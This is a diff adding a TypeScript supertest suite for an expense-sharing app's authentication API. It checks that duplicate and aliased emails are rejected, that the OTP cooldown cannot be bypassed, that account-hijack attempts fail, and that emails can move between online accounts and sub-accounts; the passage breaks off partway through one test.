@@ -1,0 +1,8916 @@
+import request from 'supertest';
+import { app } from '../api/index.ts';
+import {
+  parseSignedAmount,
+  calculateNetBalance,
+  generateWhatsAppSummary,
+  generateTransactionWhatsAppMessage,
+  generateTransactionWhatsAppUrl,
+} from '../src/utils/smartParser.ts';
+import { CURRENCY_CONFIG, convertBetweenCurrencies, convertFromBase, convertToBase, formatCurrencyValue } from '../src/utils/currencyRates.ts';
+import { CurrencyCode, Transaction, Contact, UserAccount } from '../src/types/index.ts';
+import { offlineVaultService } from '../src/services/offlineVaultService.ts';
+import { storageService } from '../src/services/storageService.ts';
+
+const targetUrl = process.env.TEST_TARGET_URL?.trim();
+const server = targetUrl ? targetUrl.replace(/\/$/, '') : app;
+
+if (typeof (global as any).localStorage === 'undefined') {
+  const store: Record<string, string> = {};
+  (global as any).localStorage = {
+    getItem: (key: string) => (key in store ? store[key] : null),
+    setItem: (key: string, value: string) => { store[key] = String(value); },
+    removeItem: (key: string) => { delete store[key]; },
+    clear: () => { Object.keys(store).forEach((k) => delete store[k]); },
+    key: (i: number) => Object.keys(store)[i] ?? null,
+    get length() { return Object.keys(store).length; },
+  };
+}
+
+describe('FairShare Logic & Security Test Suite (Double-Check Pipeline)', () => {
+  const timestamp = Date.now();
+  interface TestUser {
+    username: string;
+    email: string;
+    password: string;
+    name: string;
+    id?: string;
+  }
+
+  const testUserA: TestUser = {
+    username: `usera_${timestamp}`,
+    email: `usera_${timestamp}@example.com`,
+    password: 'Password123!',
+    name: 'User A',
+  };
+
+  const testUserB: TestUser = {
+    username: `userb_${timestamp}`,
+    email: `userb_${timestamp}@example.com`,
+    password: 'Password123!',
+    name: 'User B',
+  };
+
+  async function fetchTestOtp(email: string, directCode?: string): Promise<string> {
+    if (directCode) return directCode;
+    const res = await request(server).get(`/api/test/get-otp?email=${encodeURIComponent(email)}`);
+    return res.body?.otp || '';
+  }
+
+  beforeAll(async () => {
+    // Reset test OTP / rate limiting maps
+    await request(server).post('/api/test/reset');
+
+    // 1. Seed testUserA
+    const resA = await request(server)
+      .post('/api/auth/register-init')
+      .send(testUserA);
+    expect([200, 201]).toContain(resA.status);
+    expect(resA.body.success).toBe(true);
+    testUserA.id = resA.body.user?.id || `usr_a_${timestamp}`;
+
+    // Elevate testUserA to 100% real verified ONLINE account via OTP flow
+    const otpResA = await request(server)
+      .post('/api/auth/send-verification-otp')
+      .send({ email: testUserA.email, userId: testUserA.id });
+    const codeA = await fetchTestOtp(testUserA.email, otpResA.body?.code);
+    expect(codeA).toBeTruthy();
+    const verResA = await request(server)
+      .post('/api/auth/confirm-verify-email-otp')
+      .send({ email: testUserA.email, userId: testUserA.id, otp: codeA });
+    expect(verResA.status).toBe(200);
+    expect(verResA.body.success).toBe(true);
+    expect(verResA.body.user?.emailVerified).toBe(true);
+
+    // Reset rate limits between users
+    await request(server).post('/api/test/reset');
+
+    // 2. Seed testUserB
+    const resB = await request(server)
+      .post('/api/auth/register-init')
+      .send(testUserB);
+    expect([200, 201]).toContain(resB.status);
+    expect(resB.body.success).toBe(true);
+    testUserB.id = resB.body.user?.id || `usr_b_${timestamp}`;
+
+    // Elevate testUserB to 100% real verified ONLINE account via OTP flow
+    const otpResB = await request(server)
+      .post('/api/auth/send-verification-otp')
+      .send({ email: testUserB.email, userId: testUserB.id });
+    const codeB = await fetchTestOtp(testUserB.email, otpResB.body?.code);
+    expect(codeB).toBeTruthy();
+    const verResB = await request(server)
+      .post('/api/auth/confirm-verify-email-otp')
+      .send({ email: testUserB.email, userId: testUserB.id, otp: codeB });
+    expect(verResB.status).toBe(200);
+    expect(verResB.body.success).toBe(true);
+    expect(verResB.body.user?.emailVerified).toBe(true);
+  });
+
+  afterEach(async () => {
+    await request(server).post('/api/test/reset');
+  });
+
+  afterAll(async () => {
+    // 100% comprehensive cleanup of test accounts from server files and Cloudflare Cloud Storage
+    await request(server).post('/api/test/reset').send({
+      cleanUsers: true,
+      cleanAllTestUsers: true,
+      timestamp,
+      userIds: [testUserA.id, testUserB.id],
+      emails: [testUserA.email, testUserB.email],
+      usernames: [testUserA.username, testUserB.username],
+    });
+  });
+
+  // =========================================================================
+  // 1. منع تكرار البريد الإلكتروني تماماً (التسجيل العادي وقائمة الحسابات)
+  // =========================================================================
+  describe('1. Email Uniqueness & Duplication Prevention', () => {
+    it('detects existing email via /api/auth/check-availability', async () => {
+      const res = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ email: testUserA.email });
+
+      expect(res.status).toBe(200);
+      expect(res.body.emailChecked).toBe(true);
+      expect(res.body.emailTaken).toBe(true);
+    });
+
+    it('detects canonical Gmail email duplicate (with dots or plus alias)', async () => {
+      const gmailUser = {
+        username: `gmail_${timestamp}`,
+        email: `test.fairshare.${timestamp}@gmail.com`,
+        password: 'Password123!',
+        name: 'Gmail User',
+      };
+      const regRes = await request(server)
+        .post('/api/auth/register-init')
+        .send(gmailUser);
+      expect(regRes.body.success).toBe(true);
+
+      // Check with plus alias on same mailbox
+      const checkRes = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ email: `testfairshare.${timestamp}+promo@gmail.com` });
+
+      expect(checkRes.status).toBe(200);
+      expect(checkRes.body.emailTaken).toBe(true);
+    });
+
+    it('rejects regular registration with an already registered email (HTTP 409)', async () => {
+      const duplicateRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `another_${Date.now()}`,
+          email: testUserA.email,
+          password: 'Password123!',
+          name: 'Imposter User',
+        });
+
+      expect([409, 400]).toContain(duplicateRes.status);
+      expect(duplicateRes.body.success).toBe(false);
+      expect(duplicateRes.body.error).toBeDefined();
+    });
+
+    it('strictly rejects registration when entering identical information of an existing user and NEVER logs into the account', async () => {
+      // Submitting testUserA's exact credentials in registration
+      const identicalRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: testUserA.username,
+          email: testUserA.email,
+          password: testUserA.password,
+          name: testUserA.name,
+        });
+
+      expect([409, 400]).toContain(identicalRes.status);
+      expect(identicalRes.body.success).toBe(false);
+      expect(identicalRes.body.user).toBeUndefined();
+      expect(identicalRes.body.token).toBeUndefined();
+      expect(identicalRes.body.error).toMatch(/موجود|already exists|سجل/i);
+    });
+
+    it('strictly rejects registration with uppercase or whitespace variations of existing user info', async () => {
+      // Uppercase username and padded email
+      const variationRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `  ${testUserA.username.toUpperCase()}  `,
+          email: `  ${testUserA.email.toUpperCase()}  `,
+          password: testUserA.password,
+          name: 'Variant Name',
+        });
+
+      expect([409, 400]).toContain(variationRes.status);
+      expect(variationRes.body.success).toBe(false);
+      expect(variationRes.body.user).toBeUndefined();
+      expect(variationRes.body.token).toBeUndefined();
+      expect(variationRes.body.error).toMatch(/موجود|already exists|سجل/i);
+    });
+
+    it('strictly rejects duplicate registration via /api/auth/register endpoint and never creates user session', async () => {
+      const aliasRes = await request(server)
+        .post('/api/auth/register')
+        .send({
+          username: testUserA.username,
+          email: testUserA.email,
+          password: testUserA.password,
+          name: testUserA.name,
+        });
+
+      expect([409, 400]).toContain(aliasRes.status);
+      expect(aliasRes.body.success).toBe(false);
+      expect(aliasRes.body.user).toBeUndefined();
+      expect(aliasRes.body.token).toBeUndefined();
+      expect(aliasRes.body.error).toMatch(/موجود|already exists|سجل/i);
+    });
+
+    it('strictly rejects registration when only the username matches an existing user (different email)', async () => {
+      const userMatchRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: testUserA.username,
+          email: `brand_new_unique_${Date.now()}@example.com`,
+          password: 'Password123!',
+          name: 'Unique Email User',
+        });
+
+      expect([409, 400]).toContain(userMatchRes.status);
+      expect(userMatchRes.body.success).toBe(false);
+      expect(userMatchRes.body.user).toBeUndefined();
+      expect(userMatchRes.body.token).toBeUndefined();
+      expect(userMatchRes.body.error).toMatch(/موجود|already exists|سجل/i);
+    });
+
+    it('strictly rejects registration when only the email matches an existing user (different username)', async () => {
+      const emailMatchRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `unique_user_${Date.now()}`,
+          email: testUserA.email,
+          password: 'Password123!',
+          name: 'Unique Username User',
+        });
+
+      expect([409, 400]).toContain(emailMatchRes.status);
+      expect(emailMatchRes.body.success).toBe(false);
+      expect(emailMatchRes.body.user).toBeUndefined();
+      expect(emailMatchRes.body.token).toBeUndefined();
+      expect(emailMatchRes.body.error).toMatch(/موجود|already exists|سجل/i);
+    });
+
+    it('strictly rejects creating an account in AccountList with identical info of an existing account and NEVER logs in or grants session', async () => {
+      // 1. Availability check confirms both username and email are taken
+      const availRes = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          username: testUserA.username,
+          email: testUserA.email,
+        });
+      expect(availRes.status).toBe(200);
+      expect(availRes.body.usernameTaken).toBe(true);
+      expect(availRes.body.emailTaken).toBe(true);
+
+      // 2. Direct register-init for sub-account credentials strictly fails
+      const subRegRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: testUserA.username,
+          email: testUserA.email,
+          password: testUserA.password,
+          name: testUserA.name,
+        });
+      expect([409, 400]).toContain(subRegRes.status);
+      expect(subRegRes.body.success).toBe(false);
+      expect(subRegRes.body.user).toBeUndefined();
+      expect(subRegRes.body.token).toBeUndefined();
+
+      // 3. Attempt to hijack via /api/sync/accounts under a different owner
+      const fakeOwner = `attacker_${timestamp}`;
+      const syncAttempt = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: fakeOwner,
+          accounts: [
+            {
+              id: `hijack_sub_${timestamp}`,
+              name: 'Hijacker',
+              username: testUserA.username,
+              email: testUserA.email,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+      expect(syncAttempt.status).toBe(200);
+
+      // Verify attacker cannot login or access testUserA's account
+      const loginAttacker = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserA.username,
+          password: 'AttackerPasswordWrong!',
+        });
+      expect(loginAttacker.status).toBe(401);
+      expect(loginAttacker.body.success).toBe(false);
+    });
+
+    it('prevents sub-accounts sync from adding an email already taken by another registered user', async () => {
+      const syncRes = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_${timestamp}`,
+          accounts: [
+            {
+              id: `sub_${timestamp}_1`,
+              name: 'Sub Account 1',
+              username: `subacc1_${timestamp}`,
+              email: testUserA.email, // Taken by testUserA!
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+
+      expect(syncRes.status).toBe(200);
+
+      // Verify that the duplicate sub-account was NOT authorized in check-availability for another user
+      const checkRes = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          email: testUserA.email,
+          userId: `unrelated_user_${timestamp}`,
+        });
+      expect(checkRes.body.emailTaken).toBe(true);
+    });
+
+    it('ensures sub-account emails registered in _accounts_list are marked taken server-wide', async () => {
+      const uniqueSubEmail = `subunique_${timestamp}@example.com`;
+      const uniqueSubUser = `subunique_${timestamp}`;
+
+      // Sync sub-account with a brand new email
+      await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_${timestamp}_2`,
+          accounts: [
+            {
+              id: `sub_${timestamp}_2`,
+              name: 'Sub Account 2',
+              username: uniqueSubUser,
+              email: uniqueSubEmail,
+              mode: 'ONLINE',
+              emailVerified: true,
+            },
+          ],
+        });
+
+      // Attempt to register a new main account with this sub-account email
+      const checkRes = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ email: uniqueSubEmail });
+      expect(checkRes.body.emailTaken).toBe(true);
+
+      const regRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `third_${timestamp}`,
+          email: uniqueSubEmail,
+          password: 'Password123!',
+          name: 'Third User',
+        });
+      expect([409, 400]).toContain(regRes.status);
+      expect(regRes.body.success).toBe(false);
+    });
+  });
+
+  // =========================================================================
+  // 2. التحقق من ثغرة تجاوز مؤقت الـ 60 ثانية (Rate Limiting)
+  // =========================================================================
+  describe('2. Rate Limiting (60-second cooldown bypass protection)', () => {
+    it('blocks immediate second request to send-verification-otp within cooldown window', async () => {
+      const targetEmail = `rate_target_${timestamp}@example.com`;
+
+      // 1st OTP Request (allowed)
+      const res1 = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({
+          email: targetEmail,
+          userId: `user_rate_${timestamp}`,
+          username: `userrate_${timestamp}`,
+        });
+      expect(res1.body.success).toBe(true);
+
+      // Immediate 2nd OTP Request (must be blocked by rate limit cooldown)
+      const res2 = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({
+          email: targetEmail,
+          userId: `user_rate_${timestamp}`,
+          username: `userrate_${timestamp}`,
+        });
+
+      expect(res2.body.success).toBe(false);
+      expect(res2.body.error).toMatch(/انتظار|wait/i);
+      expect(res2.body.remainingSeconds).toBeGreaterThan(0);
+      expect(res2.body.remainingSeconds).toBeLessThanOrEqual(60);
+    });
+
+    it('prevents rate-limit cooldown bypass using uppercase or alias variations', async () => {
+      const baseEmail = `cooldown_${timestamp}@gmail.com`;
+
+      // Trigger cooldown on base email
+      const res1 = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({
+          email: baseEmail,
+          userId: `cd_usr_${timestamp}`,
+        });
+      expect(res1.body.success).toBe(true);
+
+      // Attempt to bypass by changing case and adding plus alias
+      const bypassAttempt = `COOL.DOWN_${timestamp}+bypass@GMAIL.COM`;
+      const res2 = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({
+          email: bypassAttempt,
+          userId: `cd_usr_${timestamp}`,
+        });
+
+      expect(res2.body.success).toBe(false);
+      expect(res2.body.remainingSeconds).toBeGreaterThan(0);
+    });
+
+    it('enforces 60-second cooldown on send-email-change-otp as well', async () => {
+      const changeTarget = `change_cd_${timestamp}@example.com`;
+      const initialOld = `old_cd_${timestamp}@example.com`;
+
+      const res1 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: `change_user_${timestamp}`,
+          currentEmail: initialOld,
+          newEmail: changeTarget,
+          isUnverified: true,
+        });
+      expect(res1.body.success).toBe(true);
+
+      // Immediate replay
+      const res2 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: `change_user_${timestamp}`,
+          currentEmail: initialOld,
+          newEmail: changeTarget,
+          isUnverified: true,
+        });
+
+      expect(res2.body.success).toBe(false);
+      expect(res2.body.remainingSeconds).toBeGreaterThan(0);
+    });
+  });
+
+  // =========================================================================
+  // 3. توحيد استبدال وتحديث الإيميلات في السيرفر عند تغيير البريد
+  // =========================================================================
+  describe('3. Unified Server-Wide Email Replacement & Untying Old Emails', () => {
+    it('atomically updates email across server, detaches old email, and allows old email reuse', async () => {
+      const oldEmail = `cycle_old_${timestamp}@example.com`;
+      const newEmail = `cycle_new_${timestamp}@example.com`;
+      const cycleUser = `cycle_usr_${timestamp}`;
+
+      // 1. Register account with oldEmail
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: cycleUser,
+          email: oldEmail,
+          password: 'Password123!',
+          name: 'Cycle User',
+        });
+      expect(reg.body.success).toBe(true);
+      const userId = reg.body.user.id;
+
+      // Reset rate limit to initiate change OTP
+      await request(server).post('/api/test/reset');
+
+      // 2. Send email change OTP
+      const otpReq = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId,
+          currentEmail: oldEmail,
+          newEmail,
+          username: cycleUser,
+          isUnverified: true,
+        });
+      expect(otpReq.body.success).toBe(true);
+      const otpCode = await fetchTestOtp(newEmail, otpReq.body?.code);
+      expect(otpCode).toBeTruthy();
+
+      // 3. Confirm OTP and verify email change
+      const verifyRes = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId,
+          otp: otpCode,
+          currentEmail: oldEmail,
+          newEmail,
+          username: cycleUser,
+        });
+      expect(verifyRes.body.success).toBe(true);
+      expect(verifyRes.body.user.email).toBe(newEmail);
+
+      // 4. Verification: resolve-identifier for the user returns newEmail
+      const resolveNew = await request(server)
+        .post('/api/auth/resolve-identifier')
+        .send({ identifier: cycleUser });
+      expect(resolveNew.body.success).toBe(true);
+      expect(resolveNew.body.email).toBe(newEmail);
+
+      // 5. Verification: user does NOT operate under old email anymore
+      const resolveOld = await request(server)
+        .post('/api/auth/resolve-identifier')
+        .send({ identifier: oldEmail });
+      expect(resolveOld.status).not.toBe(200);
+
+      // 6. Verification: oldEmail is fully freed and available for a new user registration!
+      const checkFreed = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ email: oldEmail });
+      expect(checkFreed.body.emailTaken).toBe(false);
+
+      const newRegistrationWithOldEmail = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `beneficiary_${timestamp}`,
+          email: oldEmail, // Reusing freed old email!
+          password: 'Password123!',
+          name: 'Beneficiary of Freed Email',
+        });
+      expect([200, 201]).toContain(newRegistrationWithOldEmail.status);
+      expect(newRegistrationWithOldEmail.body.success).toBe(true);
+    });
+
+    // =========================================================================
+    // SCENARIO 1: Boomerang Email Change (A -> B -> A) Across Account Origins
+    // =========================================================================
+    it('Scenario 1.1: Boomerang Email Change (Online Account: A -> B -> A) allows user to switch back to original email without error', async () => {
+      const boomUser = `boom_u1_${Date.now()}`;
+      const emailA = `boom_a1_${Date.now()}@example.com`;
+      const emailB = `boom_b1_${Date.now()}@example.com`;
+      const password = 'Password123!';
+
+      // 1. Register with Email A
+      const regRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: boomUser,
+          email: emailA,
+          password,
+          name: 'Boomerang Online User',
+        });
+      expect([200, 201]).toContain(regRes.status);
+      const userId = regRes.body.user.id;
+
+      // 2. Change email A -> B
+      const otpReq1 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          userId,
+          currentEmail: emailA,
+          newEmail: emailB,
+          username: boomUser,
+          isUnverified: true,
+        });
+      expect(otpReq1.body.success).toBe(true);
+      const otp1 = await fetchTestOtp(emailB, otpReq1.body?.code);
+      expect(otp1).toBeTruthy();
+
+      const verifyRes1 = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId,
+          otp: otp1,
+          currentEmail: emailA,
+          newEmail: emailB,
+          username: boomUser,
+        });
+      expect(verifyRes1.body.success).toBe(true);
+      expect(verifyRes1.body.user.email).toBe(emailB);
+
+      // 3. Change email back: B -> A (Boomerang) on the SAME online account
+      const otpReq2 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          userId,
+          currentEmail: emailB,
+          newEmail: emailA,
+          username: boomUser,
+          isUnverified: true,
+        });
+      expect(otpReq2.status).toBe(200);
+      expect(otpReq2.body.success).toBe(true);
+      const otp2 = await fetchTestOtp(emailA, otpReq2.body?.code);
+      expect(otp2).toBeTruthy();
+
+      const verifyRes2 = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId,
+          otp: otp2,
+          currentEmail: emailB,
+          newEmail: emailA,
+          username: boomUser,
+        });
+      expect(verifyRes2.status).toBe(200);
+      expect(verifyRes2.body.success).toBe(true);
+      expect(verifyRes2.body.user.email).toBe(emailA);
+
+      // 4. Verify login with Email A
+      const loginRes = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: emailA,
+          password,
+        });
+      expect(loginRes.status).toBe(200);
+      expect(loginRes.body.user.email).toBe(emailA);
+    });
+
+    it('Scenario 1.2: Boomerang Email Change (Sub-Account: A -> B -> A) allows sub-account to switch back to original email without error', async () => {
+      const now = Date.now();
+      const subUser = `sub_boom_u_${now}`;
+      const emailA = `sub_boom_a_${now}@example.com`;
+      const emailB = `sub_boom_b_${now}@example.com`;
+      const password = 'Password123!';
+      const subId = `acc_sub_boom_${now}`;
+
+      // 1. Create Sub-Account with Email A in Accounts List
+      const syncRes = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_boom_${now}`,
+          accounts: [{
+            id: subId,
+            name: 'Boomerang Sub User',
+            username: subUser,
+            email: emailA,
+            password,
+            mode: 'OFFLINE',
+          }],
+        });
+      expect(syncRes.status).toBe(200);
+
+      // 2. Sub-Account changes email A -> B
+      const otpReq1 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          userId: subId,
+          currentEmail: emailA,
+          newEmail: emailB,
+          username: subUser,
+          isUnverified: true,
+        });
+      expect(otpReq1.status).toBe(200);
+      expect(otpReq1.body.success).toBe(true);
+      const otp1 = await fetchTestOtp(emailB, otpReq1.body?.code);
+
+      const verifyRes1 = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: subId,
+          otp: otp1,
+          currentEmail: emailA,
+          newEmail: emailB,
+          username: subUser,
+        });
+      expect(verifyRes1.status).toBe(200);
+      expect(verifyRes1.body.user.email).toBe(emailB);
+
+      // 3. Sub-Account changes email BACK: B -> A on the SAME sub-account
+      const otpReq2 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          userId: subId,
+          currentEmail: emailB,
+          newEmail: emailA, // Request original email A back!
+          username: subUser,
+          isUnverified: true,
+        });
+      expect(otpReq2.status).toBe(200);
+      expect(otpReq2.body.success).toBe(true);
+      const otp2 = await fetchTestOtp(emailA, otpReq2.body?.code);
+
+      const verifyRes2 = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: subId,
+          otp: otp2,
+          currentEmail: emailB,
+          newEmail: emailA,
+          username: subUser,
+        });
+      expect(verifyRes2.status).toBe(200);
+      expect(verifyRes2.body.success).toBe(true);
+      expect(verifyRes2.body.user.email).toBe(emailA);
+
+      // 4. Verify Sub-Account login with restored Email A
+      const loginRes = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: emailA,
+          password,
+        });
+      expect(loginRes.status).toBe(200);
+      expect(loginRes.body.user.username).toBe(subUser);
+    });
+
+    // =========================================================================
+    // SCENARIO 2: Cross-Account Email Change Transfer (A -> B, then C -> A) Across 4 Ways
+    // =========================================================================
+    it('Scenario 2.1: WAY 1 (Online -> Online) Cross-Account Email Change Transfer (A -> B, then C -> A)', async () => {
+      const now = Date.now();
+      const user1 = `w1_u1_${now}`;
+      const user2 = `w1_u2_${now}`;
+      const emailA = `w1_a_${now}@example.com`;
+      const emailB = `w1_b_${now}@example.com`;
+      const emailC = `w1_c_${now}@example.com`;
+      const password = 'Password123!';
+
+      // Account 1 (Online) registers with Email A
+      const reg1 = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: user1, email: emailA, password, name: 'W1 User 1' });
+      expect([200, 201]).toContain(reg1.status);
+      const u1Id = reg1.body.user.id;
+
+      // Account 2 (Online) registers with Email C
+      const reg2 = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: user2, email: emailC, password, name: 'W1 User 2' });
+      expect([200, 201]).toContain(reg2.status);
+      const u2Id = reg2.body.user.id;
+
+      // Account 1 changes A -> B (freeing Email A)
+      const otpReq1 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({ userId: u1Id, currentEmail: emailA, newEmail: emailB, username: user1, isUnverified: true });
+      const otp1 = await fetchTestOtp(emailB, otpReq1.body?.code);
+      await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: u1Id, otp: otp1, currentEmail: emailA, newEmail: emailB, username: user1 });
+
+      // Account 2 (Online) changes C -> A (taking freed Email A)
+      const otpReq2 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({ userId: u2Id, currentEmail: emailC, newEmail: emailA, username: user2, isUnverified: true });
+      expect(otpReq2.status).toBe(200);
+      expect(otpReq2.body.success).toBe(true);
+      const otp2 = await fetchTestOtp(emailA, otpReq2.body?.code);
+
+      const verify2 = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: u2Id, otp: otp2, currentEmail: emailC, newEmail: emailA, username: user2 });
+      expect(verify2.status).toBe(200);
+      expect(verify2.body.user.email).toBe(emailA);
+
+      // Login check
+      const login2 = await request(server).post('/api/auth/login').send({ identifier: emailA, password });
+      expect(login2.status).toBe(200);
+      expect(login2.body.user.username).toBe(user2);
+    });
+
+    it('Scenario 2.2: WAY 2 (Sub-Account -> Sub-Account) Cross-Account Email Change Transfer (A -> B, then C -> A)', async () => {
+      const now = Date.now();
+      const user1 = `w2_u1_${now}`;
+      const user2 = `w2_u2_${now}`;
+      const subId1 = `acc_w2_sub1_${now}`;
+      const subId2 = `acc_w2_sub2_${now}`;
+      const emailA = `w2_a_${now}@example.com`;
+      const emailB = `w2_b_${now}@example.com`;
+      const emailC = `w2_c_${now}@example.com`;
+      const password = 'Password123!';
+
+      // Account 1 (Sub) created with Email A
+      await request(server).post('/api/sync/accounts').send({
+        userId: `owner_w2_${now}`,
+        accounts: [{ id: subId1, name: 'W2 Sub 1', username: user1, email: emailA, password, mode: 'OFFLINE' }],
+      });
+
+      // Account 2 (Sub) created with Email C
+      await request(server).post('/api/sync/accounts').send({
+        userId: `owner_w2_${now}`,
+        accounts: [{ id: subId2, name: 'W2 Sub 2', username: user2, email: emailC, password, mode: 'OFFLINE' }],
+      });
+
+      // Account 1 changes A -> B (freeing Email A)
+      const otpReq1 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({ userId: subId1, currentEmail: emailA, newEmail: emailB, username: user1, isUnverified: true });
+      const otp1 = await fetchTestOtp(emailB, otpReq1.body?.code);
+      await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: subId1, otp: otp1, currentEmail: emailA, newEmail: emailB, username: user1 });
+
+      // Account 2 changes C -> A (taking freed Email A)
+      const otpReq2 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({ userId: subId2, currentEmail: emailC, newEmail: emailA, username: user2, isUnverified: true });
+      expect(otpReq2.status).toBe(200);
+      expect(otpReq2.body.success).toBe(true);
+      const otp2 = await fetchTestOtp(emailA, otpReq2.body?.code);
+
+      const verify2 = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: subId2, otp: otp2, currentEmail: emailC, newEmail: emailA, username: user2 });
+      expect(verify2.status).toBe(200);
+      expect(verify2.body.user.email).toBe(emailA);
+
+      // Login check
+      const login2 = await request(server).post('/api/auth/login').send({ identifier: emailA, password });
+      expect(login2.status).toBe(200);
+      expect(login2.body.user.username).toBe(user2);
+    });
+
+    it('Scenario 2.3: WAY 3 (Online -> Sub-Account) Cross-Account Email Change Transfer (A -> B, then C -> A)', async () => {
+      const now = Date.now();
+      const user1 = `w3_u1_${now}`;
+      const user2 = `w3_u2_${now}`;
+      const subId2 = `acc_w3_sub2_${now}`;
+      const emailA = `w3_a_${now}@example.com`;
+      const emailB = `w3_b_${now}@example.com`;
+      const emailC = `w3_c_${now}@example.com`;
+      const password = 'Password123!';
+
+      // Account 1 (Online) registers with Email A
+      const reg1 = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: user1, email: emailA, password, name: 'W3 Online User 1' });
+      const u1Id = reg1.body.user.id;
+
+      // Account 2 (Sub) created with Email C
+      await request(server).post('/api/sync/accounts').send({
+        userId: `owner_w3_${now}`,
+        accounts: [{ id: subId2, name: 'W3 Sub 2', username: user2, email: emailC, password, mode: 'OFFLINE' }],
+      });
+
+      // Account 1 changes A -> B (freeing Email A)
+      const otpReq1 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({ userId: u1Id, currentEmail: emailA, newEmail: emailB, username: user1, isUnverified: true });
+      const otp1 = await fetchTestOtp(emailB, otpReq1.body?.code);
+      await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: u1Id, otp: otp1, currentEmail: emailA, newEmail: emailB, username: user1 });
+
+      // Account 2 (Sub) changes C -> A (taking freed Email A)
+      const otpReq2 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
+        .send({ userId: subId2, currentEmail: emailC, newEmail: emailA, username: user2, isUnverified: true });
+      expect(otpReq2.status).toBe(200);
+      expect(otpReq2.body.success).toBe(true);
+      const otp2 = await fetchTestOtp(emailA, otpReq2.body?.code);
+
+      const verify2 = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: subId2, otp: otp2, currentEmail: emailC, newEmail: emailA, username: user2 });
+      expect(verify2.status).toBe(200);
+      expect(verify2.body.user.email).toBe(emailA);
+
+      // Login check
+      const login2 = await request(server).post('/api/auth/login').send({ identifier: emailA, password });
+      expect(login2.status).toBe(200);
+      expect(login2.body.user.username).toBe(user2);
+    });
+
+    it('Scenario 2.4: WAY 4 (Sub-Account -> Online) Cross-Account Email Change Transfer (A -> B, then C -> A)', async () => {
+      const now = Date.now();
+      const user1 = `w4_u1_${now}`;
+      const user2 = `w4_u2_${now}`;
+      const subId1 = `acc_w4_sub1_${now}`;
+      const emailA = `w4_a_${now}@example.com`;
+      const emailB = `w4_b_${now}@example.com`;
+      const emailC = `w4_c_${now}@example.com`;
+      const password = 'Password123!';
+
+      // Account 1 (Sub) created with Email A
+      await request(server).post('/api/sync/accounts').send({
+        userId: `owner_w4_${now}`,
+        accounts: [{ id: subId1, name: 'W4 Sub 1', username: user1, email: emailA, password, mode: 'OFFLINE' }],
+      });
+
+      // Account 2 (Online) registers with Email C
+      const reg2 = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: user2, email: emailC, password, name: 'W4 Online User 2' });
+      const u2Id = reg2.body.user.id;
+
+      // Account 1 (Sub) changes A -> B (freeing Email A)
+      const otpReq1 = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-bypass-cooldown', 'true')
